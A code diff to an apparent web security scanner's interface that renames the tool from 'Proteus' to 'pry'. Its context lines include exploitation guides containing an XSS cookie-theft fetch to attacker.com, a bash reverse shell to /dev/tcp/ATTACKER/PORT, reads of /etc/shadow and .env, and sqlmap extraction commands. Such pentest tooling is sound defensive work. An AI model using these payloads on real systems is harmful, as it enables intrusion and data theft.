@@ -111,7 +111,7 @@ const EXPLOITATION_GUIDES: Record<string, string[]> = {
     '2. Inject payload: <script>alert(document.cookie)</script>',
     '3. If alert fires, XSS is confirmed',
     '4. For cookie theft: <script>fetch("http://attacker.com/?c="+document.cookie)</script>',
-    '5. Use Proteus Intruder to fuzz for WAF bypass payloads',
+    '5. Use pry Intruder to fuzz for WAF bypass payloads',
   ],
   'xss-dom-sinks': [
     '1. Identify the DOM sink (innerHTML, document.write, eval, etc.)',
@@ -125,7 +125,7 @@ const EXPLOITATION_GUIDES: Record<string, string[]> = {
     '2. Try basic tag: <img src=x onerror=alert(1)>',
     '3. If filtered, try event handlers: <svg onload=alert(1)>',
     '4. Test attribute injection: " onfocus=alert(1) autofocus="',
-    '5. Escalate with Proteus Intruder using XSS payload wordlists',
+    '5. Escalate with pry Intruder using XSS payload wordlists',
   ],
   'sqli-error': [
     "1. Confirm injection point with single quote: id=1'",
@@ -139,7 +139,7 @@ const EXPLOITATION_GUIDES: Record<string, string[]> = {
     '2. Compare response lengths or content differences',
     '3. Use sqlmap with --technique=B for boolean-based extraction',
     '4. Extract schema: sqlmap -u "URL" --technique=B --dbs',
-    '5. Use Proteus Intruder to automate true/false payload testing',
+    '5. Use pry Intruder to automate true/false payload testing',
   ],
   'sqli-time': [
     "1. Confirm with time delay: id=1; WAITFOR DELAY '0:0:5'-- (MSSQL)",
@@ -160,7 +160,7 @@ const EXPLOITATION_GUIDES: Record<string, string[]> = {
     '2. Read sensitive files: /etc/shadow, /etc/hosts, /proc/self/environ',
     '3. Look for application configs: ../config/database.yml, ../.env',
     '4. Try null byte bypass: ../../etc/passwd%00.png',
-    '5. Use Proteus Intruder with path traversal wordlists for deeper enumeration',
+    '5. Use pry Intruder with path traversal wordlists for deeper enumeration',
   ],
   'traversal-windows': [
     '1. Confirm traversal: ..\\..\\..\\..\\windows\\win.ini',
@@ -174,7 +174,7 @@ const EXPLOITATION_GUIDES: Record<string, string[]> = {
     '2. Establish reverse shell: | bash -i >& /dev/tcp/ATTACKER/PORT 0>&1',
     '3. Exfiltrate data: | cat /etc/passwd | base64',
     '4. Check for restricted shell and attempt breakout',
-    '5. Use Proteus Intruder to test various command separators',
+    '5. Use pry Intruder to test various command separators',
   ],
   'cmdi-semicolon': [
     '1. Confirm injection: ; id or ; whoami',
@@ -258,7 +258,7 @@ const EXPLOITATION_GUIDES: Record<string, string[]> = {
     '2. Inject XSS payload via unkeyed header (X-Forwarded-Host, etc.)',
     '3. Verify the poisoned response is cached and served to others',
     '4. Test cache key normalization differences',
-    '5. Exploit via Proteus Repeater to control exact headers',
+    '5. Exploit via pry Repeater to control exact headers',
   ],
   'info-disclosure': [
     '1. Review disclosed information: version numbers, paths, stack traces',
@@ -390,7 +390,7 @@ function buildRawRequest(finding: scanner.Finding): string {
   try {
     const parsed = new URL(finding.url)
     const path = parsed.pathname + parsed.search
-    let req = `GET ${path} HTTP/1.1\r\nHost: ${parsed.host}\r\nUser-Agent: Proteus/1.0 Security Scanner\r\nAccept: */*\r\n`
+    let req = `GET ${path} HTTP/1.1\r\nHost: ${parsed.host}\r\nUser-Agent: pry/1.0 Security Scanner\r\nAccept: */*\r\n`
     if (finding.parameter && finding.payload) {
       req += `\r\n${finding.parameter}=${finding.payload}`
     } else {
@@ -886,7 +886,7 @@ function FindingDetail({ finding }: { finding: scanner.Finding }) {
               ))}
             </ol>
             <div className="border-t border-burp-border pt-2 mt-2">
-              <span className="text-[10px] text-burp-text-muted uppercase tracking-wider">Proteus Tools</span>
+              <span className="text-[10px] text-burp-text-muted uppercase tracking-wider">pry Tools</span>
               <div className="flex flex-col gap-1 mt-1">
                 <button onClick={handleSendToRepeater} className="flex items-center gap-2 text-xs text-burp-accent hover:text-burp-text-bright transition-colors text-left">
                   <Send size={10} /> Send to Repeater for manual testing
@@ -1045,7 +1045,7 @@ export function ScannerTool() {
   const [scanTimeout, setScanTimeout] = useState(10)
   const [scanFollowRedirect, setScanFollowRedirect] = useState(true)
   const [scanMaxRedirects, setScanMaxRedirects] = useState(5)
-  const [scanUserAgent, setScanUserAgent] = useState('Proteus/1.0 Security Scanner')
+  const [scanUserAgent, setScanUserAgent] = useState('pry/1.0 Security Scanner')
   const [scanRateLimit, setScanRateLimit] = useState(0)
   const [scanVerifyTLS, setScanVerifyTLS] = useState(false)
   const [scanCustomHeaders, setScanCustomHeaders] = useState('')
